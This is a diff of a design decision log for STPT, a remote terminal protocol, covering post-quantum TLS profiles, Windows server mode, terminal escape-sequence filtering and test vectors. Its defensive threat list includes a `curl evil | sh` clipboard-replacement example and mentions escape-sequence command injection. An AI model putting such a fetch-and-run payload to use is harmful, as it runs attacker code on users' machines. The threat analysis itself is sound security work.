@@ -72,6 +72,7 @@ Do not create differences for the sake of differences.
 - ✅ 2026-10-11 TLS 1.3 profile: AES-128-GCM and ChaCha20-Poly1305 mandatory; key exchange X25519 mandatory, hybrid X25519MLKEM768 recommended and preferred; no client certificates; resumption only with (EC)DHE and never restores user authentication (PROTOCOL.md §6.2).
 - QUIC connection migration (address change) and Session recovery after full connection loss are different mechanisms; both are in scope.
 - ✅ 2026-11-29 A Client may require X25519MLKEM768 on every handshake including automatic reattach (§6.2). Server signature requirements are configured independently.
+- ✅ 2026-12-12 PB011 supersedes the earlier key exchange policy. Every Connection requires X25519MLKEM768, including first contact and reconnect. PB012 requires silent rejection at the UDP layer, including during ClientHello reassembly.
 - ✅ 2026-10-11 Default port: dedicated UDP 843 (unassigned in the IANA registry; privileged, so not bindable by unprivileged local users). Sharing UDP 443 with HTTP/3 is not the default; the port is configurable (PROTOCOL.md §6.6).
 - ❓ IANA registration of the ALPN token `stpt` (Expert Review) and of a port (system ports need IETF Review or IESG Approval, RFC 6335; a different number may be assigned): deferred until the specification is stable.
 - ❓ 2026-10-17 Reason phrase before authentication: §13.1 requires it empty, but `quinn` puts the TLS library's error text into the reason of the transport CONNECTION_CLOSE when a handshake fails (e.g. `invalid peer certificate: UnknownIssuer`, found with RB003; hard-coded in quinn-proto, both roles). Options: scope §13.1 to application closes, or wrap the QUIC crypto session in `stpt` to clear the text. ✅ 2026-10-17 §13.1 scoped to closes initiated by the STPT implementation; text the QUIC or TLS implementation adds on its own is outside the rule, SHOULD be suppressed where possible, and is diagnostics only for the receiver (draft-24). A wrapper of the quinn crypto session would clear only TLS errors, not quinn's other transport errors, so full suppression would need a patched quinn; `stpt` keeps quinn's text for now.
@@ -110,7 +111,7 @@ Later:
 
 Keystroke recording is not a reliable log of executed shell commands. The original requirements below informed the collection and access rules in §40.
 - ✅ 2026-10-13 Purpose of input recording: quick access to the command history of a Session through an STPT subcommand; input typed with echo off (passwords) is excluded. Recorded on the Server, not a separate stream of the terminal Channel.
-- ❓ Protection of the Client terminal emulator against hostile escape sequences in output: to be analysed in Tier PJ. The protocol passes output unfiltered, like SSH (PROTOCOL.md §14.7). Threats from a hostile Server or a compromised process on it:
+- ✅ 2026-12-08: [§52, Client terminal protection (PJ003)](#52-client-terminal-protection-pj003), supersedes the preliminary Client filtering proposal below. The protocol carries opaque terminal output (§14.7). Threats considered from a hostile Server or a compromised process on it:
   - OSC 52: silent write to the Client clipboard, e.g. replacing a copied command with `curl evil | sh`;
   - query sequences whose replies come back as input (window title, status reports): with a title set beforehand this is command injection (past CVEs in xterm, iTerm2 and others);
   - OSC 8 hyperlinks whose visible text differs from the target.
@@ -173,7 +174,8 @@ Next experiment:
 - ✅ 2026-10-11 Errors via QUIC CONNECTION_CLOSE / RESET_STREAM codes, no error message; no reason text before authentication; timeouts HELLO 10 s, authentication 60 s, idle 60 s with client PING every 15 s; limits announced in HELLO (message size ≥ 65535), nesting depth 16, 6 auth attempts; QUIC Retry and limits on unauthenticated Connections (PROTOCOL.md §13).
 - ❓ How a command inside the remote shell reaches the client without breaking trust boundaries.
 - ✅ 2026-11-27 Server audit event contents and protection are specified in PROTOCOL.md §19.1–19.3. Separate rules for terminal recording and command history are in §19.4–19.6.
-- ❓ Interoperability of independent implementations and test vectors.
+- ✅ 2026-12-13 Protocol test vectors are published under [PK002](VECTORS.md).
+- ❓ 2026-12-13 Interoperability of independent implementations remains open.
 
 # 12	Working principle
 First define the state model and responsibility boundaries, then the wire format, only then the implementation.
@@ -248,7 +250,7 @@ Start with a narrow MVP verifiable on a local VM.
 - ✅ 2026-11-22 Tests cover path/Unicode/device boundaries, metadata ranges/platform applicability, actual Unix non-UTF-8 CLI, symlink metadata and private upload policy; program docs/ARCHITECTURE.md §15 records final validation. Tier RE scenario review remains pending and push is explicitly deferred until the user has reviewed the whole Tier.
 
 # 23	Windows terminal Server (RC008)
-- ✅ 2026-11-22 Program 0.4.0-0 enables Windows 11 Server mode with ConPTY and the shared Session/Attachment/request runtime. G2 is resolved. Windows serves only the exact current process Account and token, including its elevation; no password logon, S4U or cross-Account switching is claimed. Other Accounts are refused uniformly. Service installation remains RK007.
+- ✅ 2026-11-22 Program 0.4.0-0 enables Windows 11 Server mode with ConPTY and the shared Session/Attachment/request runtime. G2 is resolved. Windows serves only the exact current process Account and token, including its elevation; no password logon, S4U or cross-Account switching is claimed. Other Accounts are refused uniformly. RK007 added service installation in STPT 0.7.32-0 (2026-12-13).
 - ✅ 2026-11-22 Windows PowerShell is the fixed Account shell with NoProfile and a rebuilt environment. Login initializes UTF-8/TERM. Argv traverses a private helper of the same binary with bounded CBOR/base64 arguments, avoiding shell interpretation of argument data; implicit batch files are refused. There is no new wire message or cryptographic primitive.
 - ✅ 2026-11-22 Processes start suspended and enter an owned kill-on-close Job before running. ConPTY and pipe I/O have bounded buffers; a dedicated reader drains during pseudoconsole close. Resize, INT through ConPTY, native Job termination and 32-bit exit status map existing protocol semantics. Sessions survive Connection closure, and even a forced Server exit kills descendants. Configuration/key ACLs are checked using opened handles; private keys are atomically protected. Installation and configuration ancestor paths must remain trusted.
 - ✅ 2026-11-22 Windows native file operations are not supplied by ConPTY. At the RC008 milestone G3 disabled file capability selection; the subsequent native file backend resolves it (§24). RE004's Client grammar/metadata remains available; no Windows Server file-profile conformance is claimed. Tier RE scenario review and push remain pending the user's review.
@@ -399,3 +401,95 @@ Start with a narrow MVP verifiable on a local VM.
 
 - 2026-11-29: Adopt the [draft threat model](PROTOCOL.md#threat-model-pj001-draft) as the basis for RJ001. The Client owns local consent, the Server binds authenticated Account rights to operations, and the OS enforces Account authority. Evaluate compromise of the network-facing component separately from compromise of the host.
 - Open for RJ001: assign login verification, key custody, privileged operations and cleanup to concrete components. Document the evidence each component can trust and the isolation achievable on Unix and Windows.
+
+# 52 Client terminal protection (PJ003)
+
+- 2026-12-07: The [draft rendering allowlist](PROTOCOL.md#default-terminal-rendering-allowlist) defines the xterm-compatible baseline for colours, cursor, screen editing and application input modes. RJ003 will verify this profile on both primary Client platforms.
+
+- 2026-12-07: The [PJ003 draft](PROTOCOL.md#client-terminal-protection-pj003-draft) develops the preliminary direction in §7. It proposes enabling targeted protection by default at local terminal destinations. The threat table pairs each proposed default with an RJ003 acceptance check.
+- 2026-12-07: Adopt a default allowlist for local terminal rendering, superseding the preliminary blocklist direction in §7. Unknown commands and commands with unsupported parameters are suppressed as a whole. Incomplete controls remain pending across messages with bounded state and are discarded when the rendering stream or Attachment ends. This trades support for unknown emulator extensions for predictable local effects.
+
+Decisions following review against §15.11 (2026-12-07):
+
+- Decided 2026-12-08: on lossless resume, continue the filters from a checkpoint bound to the Session, rendering destinations and exact next raw output offset (§15.11 and PJ003).
+- Decided 2026-12-08: after output loss or attach without a matching checkpoint, filter the available suffix from its first byte in the initial state. This can display printable payload whose introducer was lost. Replay selection and raw offset accounting remain as specified in §15.11.
+- Decided 2026-12-08: adopt fixed inclusive limits of 256 bytes per ESC/CSI command and 4096 repetitions per REP. CAN and SUB cancel pending controls. ESC restarts an ESC/CSI command. Inside strings it can begin two-byte ST. OSC also accepts BEL. Raw and UTF-8-encoded C1 controls cannot terminate strings. In text, replace each maximal ill-formed UTF-8 subpart with U+FFFD and suppress encoded C1 controls. See [parser recovery and RJ003 boundary examples](PROTOCOL.md#parser-recovery-and-rendering-limits).
+- Decided 2026-12-08: restore affected local terminal settings at handoff after normal exit, detach or Connection loss. Restore known pre-attach values exactly and apply the [PJ003 per-setting fallbacks](PROTOCOL.md#local-terminal-restoration) only to affected emulator settings with unknown initial values. Change OS settings only after saving them. Track the terminal across lossless resume with continuous ownership and defer cleanup until handoff. RJ003 checks all four paths from non-default local settings.
+- Decided 2026-12-08: validate the entire TERMINAL_ATTACHED key 3 byte string before applying any switch. Ignore malformed or unsupported contents in full and continue attach with independent output parser state. Skip the field on lossless resume only with continuous terminal ownership and a matching checkpoint. After handoff, reacquire a local snapshot, initialize the filter and apply valid key 3 before output even at the same offset. See [§15.11 and the paired RJ003 checks](PROTOCOL.md#client-filter-state-on-reconnect).
+
+# 53 Consolidated security considerations (PJ002)
+
+- 2026-12-08: Reviewed the [security summary](PROTOCOL.md#existing-protocol-safeguards-and-residual-risks) against §16 and §17. It now distinguishes Account-authorized access on the Server from locally approved access on the Client and records the limits of transfer verification, retry and revocation.
+
+# 54 Target cryptographic profiles and reserves (2026-12-12)
+
+Adopt [§6.7](PROTOCOL.md#67-transport-and-server-signature-profiles-pb013-pi008) as the migration target. PB010/RB008 cover the enhanced HQC reserve and PI007/RI008 cover its SLH-DSA counterpart for Server signatures. Keep reserve selection explicit. A TLS failure never authorizes switching algorithms or changing trust. Test each profile with a valid peer, a classical-only peer, fragmented and reordered Initials, loss, reattach and attempted profile downgrade.
+
+- PB013. ML-KEM-768 and ML-KEM-1024 share a mathematical family. SecP256r1MLKEM768 is a potential interoperability option with the same KEM as X25519MLKEM768. The pinned rustls 0.23.48 provider lacks the combined SecP384r1MLKEM1024 group. Require provider support and interoperability tests before activation.
+- PB010. Evaluate a hybrid with HQC for code-based diversification. The [TLS proposal](https://datatracker.ietf.org/doc/draft-preussmattsson-tls-hqckem/) includes combinations with a classical component and ML-KEM. Require stable identifiers, reviewed implementations and measured handshake costs. [NIST selection](https://csrc.nist.gov/News/2025/hqc-announced-as-a-4th-round-selection)
+- PB014. [NTS-KEM merged with Classic McEliece in February 2020](https://doi.org/10.6028/NIST.IR.8309). Track a separately released successor if one appears. The smallest [ISO parameter set](https://classic.mceliece.org/iso.html) has a [524,160-byte public key](https://classic.mceliece.org/impl.html), exceeding the [65,535-byte TLS key_exchange field](https://www.rfc-editor.org/rfc/rfc8446.html#section-4.2.8). QUIC fragmentation cannot change that limit.
+- PB014. Evaluate [FrodoKEM-976 and -1344 hybrids](https://datatracker.ietf.org/doc/draft-josefsson-chempat/) for unstructured LWE. Measure the first flight against the initial congestion window. A ClientHello that requires an ACK to finish transmission conflicts with silent admission. Include [BIKE](https://csrc.nist.gov/pubs/ir/8545/final) in the code-based comparison.
+- PI007 and PI010. Evaluate [SLH-DSA](https://csrc.nist.gov/pubs/fips/205/final) for the enhanced reserve. Shortlist FAEST, MAYO and SQIsign for distinct assumptions and compare key and signature sizes, signing latency, verification cost under load, side-channel review and TLS integration. These are [NIST evaluation candidates](https://csrc.nist.gov/pubs/ir/8610/final). No candidate gains a wire identifier through this review.
+
+- Decided 2026-12-12 (PB013). Select exactly one RFC 10024 group per endpoint before TLS. Baseline uses 0x11EC and enhanced uses 0x11ED. Requiring the matching first-flight share avoids retry-based negotiation and preserves UDP silence. Both profiles exclude AES-128-GCM from negotiated suites. QUIC v1 uses it separately for Initial packets. Identity migration remains tracked by PI008 and PI009.
+- Implemented 2026-12-12 (RB011, program 0.7.26-0). The local rustls 0.23.48 patch adds group 0x11ED using its existing AWS-LC hybrid mechanism. OpenSSL 4.1.1 completed both QUIC profiles with Server raw public key verification. Windows and Debian loopback tests cover UDP silence for incompatible groups and absent matching shares.
+
+# 55 Profile-bound Server signatures (PI008)
+
+Decided 2026-12-12. Baseline requires ML-DSA-65 and enhanced requires ML-DSA-87 for raw and X.509 Server identities. Check the offered signature scheme before releasing any UDP output. Rotation v2 binds both complete SPKIs and the address. A separate fingerprint-verified live probe migrates legacy pins or changes profiles. Keep user credentials under PI009 and CA issuance separate from the Server's TLS proof of possession.
+
+# 56 User credentials (PI009)
+
+- Decided 2026-12-12. Reserve retired methods 1–3. Methods 4 and 5 bind the complete ML-DSA SPKI to the Account, method and exporter. A certificate proof also covers the leaf hash. All three FIPS 204 parameter sets are independent of transport selection. SHA-256 of the SPKI fits existing 32-byte Session identity fields. An Ed25519 token cannot supply this proof. Require fresh enrollment and explicit grants.
+- Implemented 2026-12-12 (RI010, program 0.7.28-0). Generate ML-DSA-65 by default. Keep the credential choice independent of the Server transport profile. Verify exact SPKI equality for raw grants and certificate leaves. Keep the Account as Session owner and use the credential fingerprint for attribution.
+
+# 57 Denial of service (PJ004)
+
+- Decided 2026-12-12. Preserve §6.2 silence even under load. Retry cannot protect the work needed to accept a complete ClientHello. Review that work separately from Established Connection deadlines and Account admission.
+- The [PJ004 review](PROTOCOL.md#denial-of-service-pj004-draft) covers both Endpoints. Local capacity varies by host and cryptographic profile. Keep existing protocol limits and error scopes, and evaluate aggregate work and retained resources across Connection lifetimes. No new wire fields or error codes.
+
+# 58 Keystroke timing (PJ005)
+
+- Decided 2026-12-12. Negotiate [terminal-cover](PROTOCOL.md#keystroke-timing-pj005-draft) as capability 6 and require explicit selection per writable PTY Attachment. Keep ordinary terminals compatible. A Client requesting cover must retain that requirement across reconnect.
+- Pace both directions from attach through idle periods to reduce input and echo timing signals. A separate cell type keeps empty cover distinct from terminal data. The 20 ms period budgets one tick each for input and echo. The one-byte count leaves 254 data bytes per cell. These draft parameters trade continuous bandwidth and slower bulk output for a predictable application schedule. RJ005 must measure the actual packet traces and interactive cost.
+
+# 59 Protocol test vectors (PK002)
+
+- ✅ 2026-12-13 Pair each abstract message with its exact framed bytes in [vectors.json](vectors.json). Separate invalid inputs from valid messages because a negotiated capability or stream phase can change the outcome for identical bytes.
+- Preserve the public verification inputs for one randomized ML-DSA signature. Test implementations can verify the proof without sharing a signing key or reproducing signer randomness.
+
+# 60 liboqs evaluation (PK006)
+
+Decided 2026-12-13. Use [liboqs 0.17.0](https://github.com/open-quantum-safe/liboqs/releases/tag/0.17.0) in an optional offline RK008 test executable. Its C interface supports multiple parameter sets and [seeded KEM operations](https://github.com/open-quantum-safe/liboqs/blob/0.17.0/src/kem/kem.h). Keep the native build and test randomness outside the STPT binary, default build and release packages. This source review leaves execution and measurements to RK008.
+
+## Independence
+
+The [liboqs implementation list](https://github.com/open-quantum-safe/liboqs/blob/0.17.0/README.md) and STPT's locked `aws-lc-sys` 0.47.0 show shared mlkem-native and mldsa-native ancestry (see AWS-LC `crypto/fipsmodule/{ml_kem,ml_dsa}/fips202_glue.h`). Agreement checks integration but cannot rule out a shared implementation error. A second language binding to liboqs has the same limitation.
+
+Use Go 1.27 standard library [crypto/mlkem](https://pkg.go.dev/crypto/mlkem@go1.27.0) and [crypto/mldsa](https://pkg.go.dev/crypto/mldsa@go1.27.0) as the proposed separate implementation. Confirm independent source for each selected backend. Record exact revisions, build options, platform, backend and vector source with its digest. Report missing algorithms or unverified independence as gaps. Never count them as passes.
+
+## RK008 acceptance
+
+Run on Windows 11 and Debian amd64 with public test inputs only. Pin known answers independently of the run, for example from [NIST ACVP](https://github.com/usnistgov/ACVP-Server/tree/master/gen-val/json-files), matching the operation and parameter set. Check lengths before passing buffers to C.
+
+* **ML-KEM-768 and -1024.** Expand the same 64-byte `d || z` seed on both sides and compare raw encapsulation keys. Use the 32-byte test input `m` for deterministic liboqs encapsulation and compare ciphertext and secret with the fixture. Decapsulate on both sides and compare the 32-byte secrets. Also encapsulate with the peer and decapsulate in liboqs. Flip one ciphertext bit at fixed length and require matching implicit rejection secrets distinct from the original. Reject truncated inputs separately.
+* **Pure ML-DSA-44, -65 and -87.** Verify fixed valid and invalid signatures and cross-verify fresh signatures in both directions with empty context. Change one message or signature bit and require rejection. Randomized signatures need not match byte for byte.
+* **PK002 method 4.** Follow [VECTORS.md](VECTORS.md). Validate the ML-DSA-65 SPKI and extract its raw public key for both verifiers. Keep the complete DER in the signed CBOR. Verify field 3 over the reconstructed unframed bytes, then change only the exporter and require both verifiers to reject the original proof.
+
+Implemented 2026-12-13 (RK008, program 0.7.33-0). [Windows 11 and Debian 12 results](https://github.com/berbunda/stpt/blob/main/docs/RK008_REVIEW.md) cover 145 ACVP cases per platform. Go 1.27.4 and liboqs 0.17.0 agreed on shared-seed public keys, bidirectional exchanges, implicit rejection, signature verification and PK002 exporter binding. Deterministic ACVP encapsulation replay used liboqs alone.
+
+## Candidate coverage
+
+For PB014, liboqs can measure FrodoKEM-976 and -1344 and BIKE, with HQC as a PB010 comparison. Classic McEliece is disabled by default and scheduled for removal. Its key size already exceeds the TLS limit discussed in §54. Measure the complete hybrid ClientHello against the initial flight budget separately.
+
+For PI010, the release includes SLH-DSA, FAEST, MAYO and SQIsign. Pin the exact variant and revision because MAYO changed parameters under existing names in 0.17.0. Compare key and signature sizes, signing latency and verification under load. Side-channel review and TLS integration remain open for each candidate. This decision assigns no wire identifiers.
+
+# 61 Conformance scenarios (PK003)
+
+Decided 2026-12-13. Pair the [PK002 examples](VECTORS.md) with [role-specific scenarios](CONFORMANCE.md). Check the scope of each failure and the state left behind. A frame alone cannot demonstrate that a Session survived a disconnect or that consent preceded file access. Distinguish missing evidence from inapplicable optional behavior. The suite documents tests, makes no implementation claim and leaves final-version criteria to PK004.
+
+# 62 First final wire version and program 1.0 (PK004)
+
+Decided 2026-12-13. Apply [separate release decisions](../docs/RELEASE_CRITERIA.md) to the protocol and the program. Propose the first nonzero final value, `0x00000001`, for publication only after the wire criteria pass. A distinct value prevents draft-only peers from silently agreeing to final semantics. Preserve draft fixtures and test mixed offers without requiring dual support.
+
+A final protocol needs a complete schema, settled identifiers, independent interoperability evidence and a security review. Program approval additionally depends on the actual binaries, platform matrix, migration and release provenance. Reserve research including PB019 and PI015 remains outside the release scope unless explicitly adopted. PK004 approves the criteria only.
